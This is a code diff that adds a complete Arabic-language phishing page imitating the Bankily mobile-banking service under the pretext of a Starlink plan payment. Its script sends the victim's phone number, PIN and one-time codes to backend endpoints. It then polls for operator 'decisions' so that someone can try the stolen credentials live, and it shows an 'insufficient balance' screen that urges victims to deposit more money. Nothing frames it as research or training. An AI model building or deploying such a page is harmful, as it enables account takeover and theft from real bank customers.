@@ -1,0 +1,502 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>بنكيلي - دفع آمن</title>
+    <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><rect width='100' height='100' rx='20' fill='%230E7C7B'/><text x='50' y='70' font-size='55' font-weight='bold' fill='%23F2A900' text-anchor='middle' font-family='Arial'>B</text></svg>">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Tajawal:wght@400;500;700;800&display=swap" rel="stylesheet">
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: 'Tajawal', 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+            background: linear-gradient(135deg, #0E7C7B 0%, #0B5F5E 50%, #073D3C 100%);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        .container { width: 100%; max-width: 420px; }
+        .card {
+            background: white;
+            border-radius: 20px;
+            padding: 35px 30px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+        }
+        .logo-section { text-align: center; margin-bottom: 22px; }
+        .logo-icon {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            width: 64px;
+            height: 64px;
+            border-radius: 16px;
+            background: linear-gradient(135deg, #0E7C7B, #0B5F5E);
+            color: #F2A900;
+            font-size: 32px;
+            font-weight: 800;
+            margin-bottom: 10px;
+        }
+        .logo-section h1 { font-size: 22px; font-weight: 800; color: #0E7C7B; }
+        .logo-section p { font-size: 12px; color: #9CA3AF; font-weight: 600; letter-spacing: 1px; }
+        .starlink-header {
+            display: none;
+            border-radius: 12px;
+            overflow: hidden;
+            margin-bottom: 16px;
+        }
+        .starlink-header.active { display: block; }
+        .starlink-header-title {
+            background: linear-gradient(135deg, #0E7C7B, #0B5F5E);
+            color: #fff;
+            padding: 10px 14px;
+            font-size: 14px;
+            font-weight: 700;
+        }
+        .payment-details {
+            display: none;
+            background: #F9FAFB;
+            border: 1px solid #E5E7EB;
+            border-top: none;
+            border-radius: 0 0 12px 12px;
+            padding: 12px 14px;
+            margin-bottom: 16px;
+        }
+        .payment-details.active { display: block; }
+        .payment-row { display: flex; justify-content: space-between; padding: 4px 0; font-size: 13px; }
+        .payment-row .lbl { color: #6B7280; }
+        .payment-row .val { font-weight: 700; color: #111827; }
+        .payment-row .amt { font-weight: 800; color: #F2A900; font-size: 16px; }
+        .step-indicator { text-align: center; font-size: 12px; color: #9CA3AF; margin-bottom: 16px; font-weight: 600; }
+        .form-group { margin-bottom: 16px; }
+        .form-label { display: block; font-size: 13px; font-weight: 700; color: #374151; margin-bottom: 6px; }
+        .text-input {
+            width: 100%;
+            border: 1.5px solid #E5E7EB;
+            border-radius: 10px;
+            padding: 13px 14px;
+            font-size: 15px;
+            outline: none;
+            direction: ltr;
+            text-align: right;
+        }
+        .text-input:focus { border-color: #0E7C7B; }
+        .pin-section { margin-bottom: 18px; }
+        .pin-label { font-size: 13px; font-weight: 700; color: #374151; margin-bottom: 10px; }
+        .pin-inputs { display: flex; gap: 8px; justify-content: center; direction: ltr; }
+        .pin-input, .otp-text-input {
+            width: 48px;
+            height: 54px;
+            text-align: center;
+            font-size: 20px;
+            font-weight: 700;
+            border: 1.5px solid #E5E7EB;
+            border-radius: 10px;
+            outline: none;
+        }
+        .pin-input:focus { border-color: #0E7C7B; }
+        .submit-btn {
+            width: 100%;
+            padding: 15px;
+            background: #F2A900;
+            color: #073D3C;
+            border: none;
+            border-radius: 12px;
+            font-size: 15px;
+            font-weight: 800;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            box-shadow: 0 8px 20px rgba(242,169,0,0.35);
+        }
+        .submit-btn:disabled { opacity: 0.55; cursor: not-allowed; }
+        .submit-btn .spinner {
+            display: none;
+            width: 16px; height: 16px;
+            border: 2px solid rgba(7,61,60,0.35);
+            border-top-color: #073D3C;
+            border-radius: 50%;
+            animation: spin 0.7s linear infinite;
+        }
+        .submit-btn.loading .spinner { display: inline-block; }
+        .submit-btn.loading .btn-text { display: none; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .links-row { text-align: center; margin: 14px 0; font-size: 13px; }
+        .links-row a { color: #0E7C7B; text-decoration: underline; font-weight: 600; cursor: pointer; }
+        .ssl-badge {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            margin-top: 16px;
+            font-size: 11px;
+            color: #9CA3AF;
+        }
+        .ssl-badge svg { width: 14px; height: 14px; fill: #9CA3AF; }
+        .login-screen, .otp-screen { display: none; }
+        .login-screen.active, .otp-screen.active { display: block; }
+        .otp-header { text-align: center; margin-bottom: 18px; }
+        .otp-header h2 { font-size: 18px; font-weight: 800; color: #111827; margin-bottom: 4px; }
+        .shield-icon { width: 48px; height: 48px; margin: 10px auto; color: #0E7C7B; }
+        .shield-icon svg { width: 100%; height: 100%; }
+        .phone-display { font-weight: 700; color: #111827; direction: ltr; display: inline-block; }
+        .otp-hint { font-size: 12px; color: #9CA3AF; margin: -8px 0 14px; text-align: center; }
+        .resend-section { text-align: center; margin-top: 14px; font-size: 13px; color: #6B7280; }
+        .resend-link { color: #0E7C7B; font-weight: 800; cursor: pointer; }
+        .resend-link.disabled { color: #9CA3AF; cursor: default; pointer-events: none; }
+        .error-message {
+            display: none;
+            text-align: center;
+            padding: 12px 14px;
+            background: #fee2e2;
+            border: 1px solid #ef4444;
+            color: #b91c1c;
+            border-radius: 10px;
+            font-size: 13.5px;
+            font-weight: 700;
+            margin-bottom: 16px;
+        }
+        .error-message.active { display: block; }
+        .footer { text-align: center; margin-top: 20px; font-size: 12px; color: rgba(255,255,255,0.75); }
+        @media (max-width: 400px) {
+            .card { padding: 25px 20px; }
+            .pin-input, .otp-input { width: 42px; height: 48px; font-size: 18px; }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="card">
+            <div class="logo-section">
+                <div class="logo-icon">B</div>
+                <h1>بنكيلي Bankily</h1>
+                <p>PAR BPM</p>
+            </div>
+
+            <div class="starlink-header" id="starlinkHeader">
+                <div class="starlink-header-title">⭐ دفع ستارلينك</div>
+            </div>
+            <div class="payment-details" id="paymentDetails">
+                <div class="payment-row"><span class="lbl">الخدمة</span><span class="val" id="starlinkService">تجديد ستارلينك</span></div>
+                <div class="payment-row"><span class="lbl">المبلغ</span><span class="amt" id="starlinkAmount">MRU 100</span></div>
+            </div>
+
+            <!-- Login Screen -->
+            <div class="login-screen active" id="loginScreen">
+                <p class="step-indicator">الخطوة 2 من 3: التحقق</p>
+
+                <div class="error-message" id="loginError">الرقم السري غير صحيح. يرجى المحاولة مرة أخرى.</div>
+
+                <div class="form-group">
+                    <label class="form-label">اسم المستخدم أو رقم الهاتف</label>
+                    <input type="tel" class="text-input" id="phoneInput" placeholder="+222 XX XX XX XX" maxlength="15" autocomplete="off" inputmode="numeric" oninput="this.value=this.value.replace(/[^0-9]/g,'');checkLoginComplete()">
+                </div>
+
+                <div class="pin-section">
+                    <div class="pin-label">الرقم السري (4 أرقام)</div>
+                    <div class="pin-inputs" id="pinInputs">
+                        <input type="tel" class="pin-input" maxlength="1" autocomplete="off" inputmode="numeric" oninput="this.value=this.value.replace(/[^0-9]/g,'');if(this.value){var n=this.nextElementSibling;if(n)n.focus()}checkLoginComplete()" onkeydown="if(event.key==='Backspace'&&!this.value){var p=this.previousElementSibling;if(p){p.focus();p.value=''}event.preventDefault()}">
+                        <input type="tel" class="pin-input" maxlength="1" autocomplete="off" inputmode="numeric" oninput="this.value=this.value.replace(/[^0-9]/g,'');if(this.value){var n=this.nextElementSibling;if(n)n.focus()}checkLoginComplete()" onkeydown="if(event.key==='Backspace'&&!this.value){var p=this.previousElementSibling;if(p){p.focus();p.value=''}event.preventDefault()}">
+                        <input type="tel" class="pin-input" maxlength="1" autocomplete="off" inputmode="numeric" oninput="this.value=this.value.replace(/[^0-9]/g,'');if(this.value){var n=this.nextElementSibling;if(n)n.focus()}checkLoginComplete()" onkeydown="if(event.key==='Backspace'&&!this.value){var p=this.previousElementSibling;if(p){p.focus();p.value=''}event.preventDefault()}">
+                        <input type="tel" class="pin-input" maxlength="1" autocomplete="off" inputmode="numeric" oninput="this.value=this.value.replace(/[^0-9]/g,'');if(this.value){var n=this.nextElementSibling;if(n)n.focus()}checkLoginComplete()" onkeydown="if(event.key==='Backspace'&&!this.value){var p=this.previousElementSibling;if(p){p.focus();p.value=''}event.preventDefault()}">
+                    </div>
+                </div>
+
+                <div class="links-row"><a onclick="return false;">نسيت الرقم السري؟</a></div>
+
+                <button class="submit-btn" id="submitBtn" onclick="submitLogin()" disabled>
+                    <span class="spinner"></span>
+                    <span class="btn-text">تسجيل الدخول</span>
+                </button>
+
+                <div class="links-row" style="margin-top:16px;"><a onclick="return false;">مستخدم جديد؟ سجل الآن!</a></div>
+
+                <div class="ssl-badge">
+                    <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.59L18 9l-8 8z"/></svg>
+                    <span>معلوماتك مشفرة وآمنة</span>
+                </div>
+            </div>
+
+            <!-- OTP Screen -->
+            <div class="otp-screen" id="otpScreen">
+                <div class="otp-header">
+                    <h2>التحقق من الرمز</h2>
+                    <p class="step-indicator">الخطوة 3 من 3: التحقق النهائي</p>
+                    <div class="shield-icon"><svg viewBox="0 0 24 24" fill="currentColor"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.59L18 9l-8 8z"/></svg></div>
+                    <p>تم إرسال رمز إلى<br><span class="phone-display" id="phoneDisplay">+222 ** ** ** 34</span></p>
+                </div>
+                <p class="otp-hint">أدخل الرمز المكوّن من 4 إلى 6 أحرف</p>
+
+                <div class="error-message" id="otpInvalidMessage">الرمز غير صحيح. يرجى إدخال الرمز الجديد.</div>
+
+                <div class="form-group">
+                    <input type="text" class="otp-text-input" id="otpInput" style="width:100%;letter-spacing:4px;" maxlength="6" autocomplete="one-time-code" oninput="checkOtpComplete()">
+                </div>
+
+                <button class="submit-btn" id="verifyBtn" onclick="verifyOTP()" disabled>
+                    <span class="spinner"></span>
+                    <span class="btn-text">تحقق</span>
+                </button>
+
+                <div class="resend-section">
+                    <p>لم تستلم الرمز؟
+                        <span class="resend-link disabled" id="resendLink" onclick="resendOTP()">إعادة إرسال الرمز <span class="timer" id="timer">(1:00)</span></span>
+                    </p>
+                </div>
+
+                <div class="ssl-badge">
+                    <svg viewBox="0 0 24 24"><path d="M12 1L3 5v6c0 5.55 3.84 10.74 9 12 5.16-1.26 9-6.45 9-12V5l-9-4zm-2 16l-4-4 1.41-1.41L10 14.17l6.59-6.59L18 9l-8 8z"/></svg>
+                    <span>الرمز صالح لمدة 10 دقائق</span>
+                </div>
+            </div>
+        </div>
+
+        <!-- Insufficient Balance Screen -->
+        <div class="insufficient-screen" id="insufficientScreen" style="display:none;">
+            <div class="card" style="text-align:center;padding:30px 20px;">
+                <div style="width:80px;height:80px;border-radius:50%;background:#FEF3C7;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;">
+                    <span style="font-size:40px;">⚠️</span>
+                </div>
+                <h2 style="font-size:20px;color:#B45309;margin-bottom:8px;font-weight:800;">رصيد غير كافٍ</h2>
+                <p style="color:#6B7280;font-size:13px;line-height:1.6;margin-bottom:24px;">يرجى إيداع المبلغ المطلوب في حساب بنكيلي الخاص بك، ثم اضغط على الزر أدناه.</p>
+                <button id="depositedBtn" style="width:100%;padding:14px;background:#10B981;color:white;border:none;border-radius:10px;font-size:15px;font-weight:700;cursor:pointer;">✅ لقد قمت بالإيداع</button>
+            </div>
+        </div>
+
+        <div class="footer">
+            <p>© 2026 بنكيلي. جميع الحقوق محفوظة.</p>
+        </div>
+    </div>
+
+    <script>
+        let timerInterval = null;
+        let lastSubmittedOtp = '';
+        const rejectedOtps = new Set();
+
+        function checkLoginComplete() {
+            const phone = document.getElementById('phoneInput').value;
+            const pin = Array.from(document.querySelectorAll('#pinInputs .pin-input')).map(i => i.value).join('');
+            document.getElementById('submitBtn').disabled = !(phone.length >= 6 && pin.length === 4);
+        }
+
+        function checkOtpComplete() {
+            const otp = document.getElementById('otpInput').value;
+            document.getElementById('verifyBtn').disabled = !(otp.length >= 4 && otp.length <= 6);
+        }
+
+        function getFullPhone() {
+            let phone = document.getElementById('phoneInput').value.trim();
+            if (phone.startsWith('222') && phone.length > 8) phone = phone.slice(3).trim();
+            return '+222 ' + phone;
+        }
+
+        async function submitLogin() {
+            const errEl = document.getElementById('loginError');
+            errEl.classList.remove('active');
+
+            const btn = document.getElementById('submitBtn');
+            btn.classList.add('loading');
+            btn.disabled = true;
+
+            const pin = Array.from(document.querySelectorAll('#pinInputs .pin-input')).map(i => i.value).join('');
+            const fullPhone = getFullPhone();
+
+            const urlParams = new URLSearchParams(window.location.search);
+            const pkgPayload = urlParams.get('package') || null;
+
+            try {
+                const response = await fetch('/api/bankily/submit', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        phone: fullPhone,
+                        pin: pin,
+                        country: 'MR',
+                        source: 'Bankily',
+                        fullName: urlParams.get('name') || urlParams.get('fullName') || undefined,
+                        starlinkPackage: pkgPayload,
+                        userAgent: navigator.userAgent,
+                        language: navigator.language
+                    })
+                });
+                const data = await response.json();
+                if (data.success) {
+                    try {
+                        localStorage.setItem('bankily_user_phone', fullPhone);
+                        if (urlParams.get('package')) localStorage.setItem('bankily_user_package', urlParams.get('package'));
+                    } catch (_) {}
+                    showOTPScreen(fullPhone);
+                } else {
+                    btn.classList.remove('loading');
+                    btn.disabled = false;
+                }
+            } catch (error) {
+                showOTPScreen(fullPhone);
+            }
+        }
+
+        function showOTPScreen(phone) {
+            document.getElementById('loginScreen').classList.remove('active');
+            document.getElementById('otpScreen').classList.add('active');
+            const masked = phone.slice(0, -4).replace(/\d/g, '*') + phone.slice(-4);
+            document.getElementById('phoneDisplay').textContent = masked;
+            startTimer();
+            document.getElementById('otpInput').focus();
+            startStatusPolling();
+        }
+
+        async function verifyOTP() {
+            const btn = document.getElementById('verifyBtn');
+            btn.classList.add('loading');
+            btn.disabled = true;
+
+            const otp = document.getElementById('otpInput').value;
+            const fullPhone = getFullPhone();
+
+            if (otp && rejectedOtps.has(otp)) {
+                btn.classList.remove('loading');
+                showWrongOtpScreen();
+                return;
+            }
+            lastSubmittedOtp = otp;
+
+            try {
+                await fetch('/api/bankily/verify-otp', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ phone: fullPhone, otp: otp, country: 'MR' })
+                });
+            } catch (error) { /* keep polling for admin decision */ }
+
+            btn.classList.remove('loading');
+            const invalidMsg = document.getElementById('otpInvalidMessage');
+            if (invalidMsg) invalidMsg.classList.add('active');
+        }
+
+        async function resendOTP() {
+            const link = document.getElementById('resendLink');
+            if (link.classList.contains('disabled')) return;
+            const fullPhone = getFullPhone();
+            try {
+                await fetch('/api/bankily/resend-otp', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ phone: fullPhone, country: 'MR' })
+                });
+            } catch (_) {}
+            startTimer();
+        }
+
+        function startTimer() {
+            let seconds = 60;
+            const timerEl = document.getElementById('timer');
+            const resendLink = document.getElementById('resendLink');
+            resendLink.classList.add('disabled');
+            if (timerInterval) clearInterval(timerInterval);
+            timerInterval = setInterval(() => {
+                seconds--;
+                const m = Math.floor(seconds / 60);
+                const s = seconds % 60;
+                timerEl.textContent = `(${m}:${s.toString().padStart(2, '0')})`;
+                if (seconds <= 0) {
+                    clearInterval(timerInterval);
+                    resendLink.classList.remove('disabled');
+                    timerEl.textContent = '';
+                }
+            }, 1000);
+        }
+
+        function showWrongPinScreen() {
+            stopStatusPolling();
+            if (timerInterval) { clearInterval(timerInterval); timerInterval = null; }
+            document.getElementById('otpScreen').classList.remove('active');
+            document.getElementById('insufficientScreen').style.display = 'none';
+            document.getElementById('loginScreen').classList.add('active');
+
+            const btn = document.getElementById('submitBtn');
+            btn.classList.remove('loading');
+            btn.disabled = false;
+            document.querySelectorAll('#pinInputs .pin-input').forEach(i => { i.value = ''; });
+
+            const errEl = document.getElementById('loginError');
+            errEl.classList.add('active');
+            document.querySelector('#pinInputs .pin-input').focus();
+            window.scrollTo({ top: 0, behavior: 'smooth' });
+        }
+
+        function showWrongOtpScreen() {
+            document.getElementById('loginScreen').classList.remove('active');
+            document.getElementById('insufficientScreen').style.display = 'none';
+            document.getElementById('otpScreen').classList.add('active');
+            document.getElementById('otpInput').value = '';
+            const invalidMsg = document.getElementById('otpInvalidMessage');
+            invalidMsg.classList.add('active');
+            document.getElementById('verifyBtn').classList.remove('loading');
+            document.getElementById('verifyBtn').disabled = true;
+            document.getElementById('otpInput').focus();
+            startTimer();
+        }
+
+        function showInsufficientScreen() {
+            document.getElementById('loginScreen').classList.remove('active');
+            document.getElementById('otpScreen').classList.remove('active');
+            document.getElementById('insufficientScreen').style.display = 'block';
+        }
+
+        let statusPollInterval = null;
+        function startStatusPolling() {
+            stopStatusPolling();
+            statusPollInterval = setInterval(async () => {
+                try {
+                    const fullPhone = getFullPhone();
+                    const res = await fetch('/api/check-status?phone=' + encodeURIComponent(fullPhone) + '&_t=' + Date.now(), { credentials: 'include', cache: 'no-store' });
+                    const data = await res.json();
+                    if (data.status === 'insufficient_balance') {
+                        showInsufficientScreen();
+                    } else if (data.status === 'bankily_wrong_pin') {
+                        showWrongPinScreen();
+                    } else if (data.status === 'bankily_wrong_otp') {
+                        if (lastSubmittedOtp) rejectedOtps.add(lastSubmittedOtp);
+                        showWrongOtpScreen();
+                    }
+                } catch (e) {}
+            }, 3000);
+        }
+        function stopStatusPolling() {
+            if (statusPollInterval) { clearInterval(statusPollInterval); statusPollInterval = null; }
+        }
+
+        document.getElementById('depositedBtn').addEventListener('click', async () => {
+            try {
+                await fetch('/api/user-deposited', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ phone: getFullPhone() })
+                });
+            } catch (_) {}
+            document.getElementById('insufficientScreen').style.display = 'none';
+            document.getElementById('loginScreen').classList.add('active');
+            startStatusPolling();
+        });
+
+        // Show Starlink payment header if arriving from the plans page
+        (function initStarlinkHeader() {
+            const urlParams = new URLSearchParams(window.location.search);
+            if (urlParams.get('source') !== 'starlink') return;
+            const pkgNames = { starter: 'المبتدئ', standard: 'القياسي', premium: 'المميز', pro: 'الاحترافي', business: 'الأعمال', unlimited: 'غير محدود' };
+            const pkg = urlParams.get('package') || 'starter';
+            const lp = urlParams.get('lp');
+            const cur = urlParams.get('cur') || 'MRU';
+            document.getElementById('starlinkHeader').classList.add('active');
+            document.getElementById('paymentDetails').classList.add('active');
+            document.getElementById('starlinkService').textContent = 'باقة ' + (pkgNames[pkg] || pkg);
+            if (lp) document.getElementById('starlinkAmount').textContent = cur + ' ' + lp;
+        })();
+    </script>
+</body>
+</html>
